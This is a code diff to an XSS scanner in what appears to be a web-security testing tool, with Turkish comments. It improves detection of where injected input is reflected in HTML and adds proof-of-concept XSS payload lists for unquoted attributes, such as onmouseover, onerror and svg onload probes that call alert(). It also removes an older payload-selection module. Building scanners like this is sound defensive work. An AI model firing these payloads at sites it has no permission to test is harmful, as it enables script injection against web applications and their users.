@@ -5,8 +5,6 @@ import re
 import string
 import time
 import uuid
-from dataclasses import dataclass
-from enum import Enum, auto
 from typing import Any, Callable, List, Dict, Optional, Tuple, TYPE_CHECKING
 from urllib.parse import urlparse, parse_qsl, urlencode, urlunparse
 
@@ -53,6 +51,7 @@ class ReflectionQualityScorer:
         "script":      1.0,   # direct JS execution
         "attr_double": 0.85,  # break out of attribute
         "attr_single": 0.85,
+        "attr_unquoted": 0.85,
         "attr":        0.85,
         "html":        0.75,  # inject new tags
         "style":       0.60,  # CSS expression / tag break
@@ -186,15 +185,34 @@ def _detect_reflection_context(html_text: str, canary: str) -> str:
     if last_open_comment > last_close_comment:
         return "comment"
 
-    # Inside an attribute value? (look for unmatched quote after last tag open)
+    # Inside a tag / attribute value? Scan from the last '<' honouring quote
+    # state: a '>' OUTSIDE quotes closes the tag (we're then in a text node).
+    # [Fix] Eski sayım ("tırnak sayısı tekse attr") tag kapandıktan sonraki
+    # metindeki tırnakları da sayıyordu: `<p class="a">metin "CANARY` → yanlışlıkla
+    # attr_double. Ayrıca tırnaksız attribute (`<a href=CANARY>`) hiç tanınmıyordu
+    # (eski analyze_reflection'daki HTML_ATTR_UNQUOTED yeteneği buraya taşındı).
     last_tag_start = before.rfind("<")
     if last_tag_start != -1:
         tag_section = before[last_tag_start:]
-        # Count quotes — if odd number of " or ' -> we're inside an attribute value
-        if tag_section.count('"') % 2 == 1:
-            return "attr_double"
-        if tag_section.count("'") % 2 == 1:
-            return "attr_single"
+        quote = ""
+        in_tag = True
+        for ch in tag_section[1:]:
+            if quote:
+                if ch == quote:
+                    quote = ""
+            elif ch in ('"', "'"):
+                quote = ch
+            elif ch == ">":
+                in_tag = False
+                break
+        if in_tag:
+            if quote == '"':
+                return "attr_double"
+            if quote == "'":
+                return "attr_single"
+            # Tırnaksız değer: `name=deger` canary'ye boşluksuz bitişik
+            if re.search(r"=[^\s\"'<>`]*$", tag_section):
+                return "attr_unquoted"
 
     return "html"
 
@@ -222,6 +240,13 @@ _CTX_PAYLOADS: Dict[str, List[str]] = {
         "' autofocus onfocus='alert(1)",
         "'><img src=x onerror=alert(1)>",
         "'><script>alert(1)</script>",
+    ],
+    # Tırnaksız attribute değeri: boşlukla yeni attribute aç ya da tag'i kapat
+    "attr_unquoted": [
+        "x onmouseover=alert(1)",
+        "x autofocus onfocus=alert(1)",
+        "><img src=x onerror=alert(1)>",
+        "><script>alert(1)</script>",
     ],
     "comment": [
         "-->alert(1)<!--",
@@ -408,6 +433,12 @@ class XSSScanner(BaseScanner):
                 "'><img src=x onerror=alert(document.domain)>",
                 "'><svg onload=alert(document.domain)>",
             ],
+            "attr_unquoted": [
+                "x onmouseover=alert(document.domain)",
+                "x autofocus onfocus=alert(document.domain)",
+                "><img src=x onerror=alert(document.domain)>",
+                "><svg onload=alert(document.domain)>",
+            ],
         }
 
         # WAF bypass payload variants
@@ -490,7 +521,7 @@ class XSSScanner(BaseScanner):
             else:
                 result["encoded"] = True
                 result["confidence"] = "low"
-        elif context in ("attr", "attr_double", "attr_single"):
+        elif context in ("attr", "attr_double", "attr_single", "attr_unquoted"):
             if re.search(r'on\w+\s*=\s*["\']?alert', response_text, re.I):
                 result["executable"] = True
                 result["confidence"] = "high"
@@ -1001,108 +1032,6 @@ class XSSScanner(BaseScanner):
 def run(url, session=None, results=None, debug=False, oast_domain: str = None, **kwargs):
     scanner = XSSScanner(session, results, debug, oast_domain=oast_domain)
     scanner.run(url, results=results, **kwargs)
-
-
-# ===========================================================================
-# MERGED FROM: websecure/core/reflection.py
-# Adaptive Reflection Analyzer — context-aware XSS payload selection
-# ===========================================================================
-"""
-Adaptive Reflection Analyzer for WebSecure (Level 3)
-
-Bu modül, bir input'un HTTP yanıtında nereye yansıdığını (HTML Body, Attribute, Script vb.) analiz eder.
-Bu sayede "context-aware" payload seçimi yapılabilir.
-"""
-
-
-class ReflectionType(Enum):
-    NONE = auto()                   # Yansıma yok
-    HTML_TEXT = auto()              # <div>INPUT</div>
-    HTML_ATTR_DOUBLE = auto()       # <div class="INPUT">
-    HTML_ATTR_SINGLE = auto()       # <div class='INPUT'>
-    HTML_ATTR_UNQUOTED = auto()     # <div class=INPUT>
-    SCRIPT_BLOCK = auto()           # <script>var x = "INPUT";</script>
-    SCRIPT_QUOTED = auto()          # <script>var x = "INPUT";</script>
-    COMMENT = auto()                # <!-- INPUT -->
-
-
-@dataclass
-class ReflectionPoints:
-    canary: str
-    contexts: List[ReflectionType]
-    raw_response: str = ""
-
-
-def analyze_reflection(response_text: str, canary: str) -> ReflectionPoints:
-    """
-    Verilen canary değerinin response içindeki konumlarını analiz eder.
-    """
-    if not response_text or canary not in response_text:
-        return ReflectionPoints(canary, [ReflectionType.NONE], response_text)
-
-    contexts = []
-
-    script_blocks = re.findall(r'<script[^>]*>(.*?)</script>', response_text, re.DOTALL | re.IGNORECASE)
-    in_script = False
-    for block in script_blocks:
-        if canary in block:
-            in_script = True
-            if f'"{canary}"' in block or f"'{canary}'" in block:
-                contexts.append(ReflectionType.SCRIPT_QUOTED)
-            else:
-                contexts.append(ReflectionType.SCRIPT_BLOCK)
-            break
-
-    if not in_script:
-        if re.search(f'="[^"]*{canary}[^"]*"', response_text):
-            contexts.append(ReflectionType.HTML_ATTR_DOUBLE)
-        elif re.search(f"='[^']*{canary}[^']*'", response_text):
-            contexts.append(ReflectionType.HTML_ATTR_SINGLE)
-        elif re.search(f'=[^"\'\\s>]*{canary}[^"\'\\s>]*', response_text):
-            contexts.append(ReflectionType.HTML_ATTR_UNQUOTED)
-        elif re.search(f'<!--.*{canary}.*-->', response_text, re.DOTALL):
-            contexts.append(ReflectionType.COMMENT)
-        else:
-            contexts.append(ReflectionType.HTML_TEXT)
-
-    return ReflectionPoints(canary, list(set(contexts)), response_text)
-
-
-def get_payloads_for_context(ctx: ReflectionType) -> List[str]:
-    """Bulunan bağlama göre en etkili payload'ları döndürür."""
-    if ctx == ReflectionType.HTML_TEXT:
-        return [
-            "<script>alert(1)</script>",
-            "<img src=x onerror=alert(1)>",
-            "<svg/onload=alert(1)>",
-        ]
-    elif ctx == ReflectionType.HTML_ATTR_DOUBLE:
-        return [
-            '"><script>alert(1)</script>',
-            '" onmouseover="alert(1)',
-            '" autofocus onfocus="alert(1)',
-        ]
-    elif ctx == ReflectionType.HTML_ATTR_SINGLE:
-        return [
-            "'><script>alert(1)</script>",
-            "' onmouseover='alert(1)",
-            "' autofocus onfocus='alert(1)",
-        ]
-    elif ctx == ReflectionType.SCRIPT_BLOCK:
-        return [
-            ";alert(1);//",
-            "alert(1);",
-            "</script><script>alert(1)</script>",
-        ]
-    elif ctx == ReflectionType.SCRIPT_QUOTED:
-        return [
-            "';alert(1);//",
-            '";alert(1);//',
-            "\\';alert(1);//",
-        ]
-    elif ctx == ReflectionType.COMMENT:
-        return ["--> <script>alert(1)</script>"]
-    return []
 
 
 # ===========================================================================
